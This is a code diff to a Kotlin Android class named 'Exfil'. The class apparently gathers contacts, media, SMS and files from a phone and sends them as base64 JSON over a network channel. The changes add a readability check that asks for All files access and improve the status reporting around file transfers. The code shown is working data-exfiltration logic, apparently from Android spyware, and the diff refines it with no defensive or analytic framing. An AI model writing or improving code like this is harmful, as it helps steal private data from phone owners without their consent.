@@ -7,7 +7,6 @@ import android.provider.ContactsContract
 import android.provider.MediaStore
 import android.provider.Telephony
 import android.util.Base64
-import org.json.JSONArray
 import org.json.JSONObject
 import java.io.File
 
@@ -26,7 +25,6 @@ object Exfil {
     }
 
     private fun sendItem(net: Net?, type: String, name: String, b64: String) {
-        // resize photo to fit < 150KB
         val resized = resizeBase64(b64, 800, 75)
         net?.send(JSONObject().apply {
             put("type", type)
@@ -87,6 +85,11 @@ object Exfil {
                 net?.send(JSONObject().put("type", "files_done").put("path", path))
                 return
             }
+            if (!dir.canRead()) {
+                setStatus("files: cannot read: $realPath (need All files access)")
+                net?.send(JSONObject().put("type", "files_done").put("path", path))
+                return
+            }
             var count = 0
             dir.listFiles()?.forEach { f ->
                 if (f.isDirectory) {
@@ -112,7 +115,7 @@ object Exfil {
                 count++
             }
             net?.send(JSONObject().put("type", "files_done").put("path", path))
-            setStatus("files sent: $count items")
+            setStatus("files sent: $count items ($realPath)")
         } catch (e: Exception) {
             setStatus("files FAIL: ${e.message}")
         }
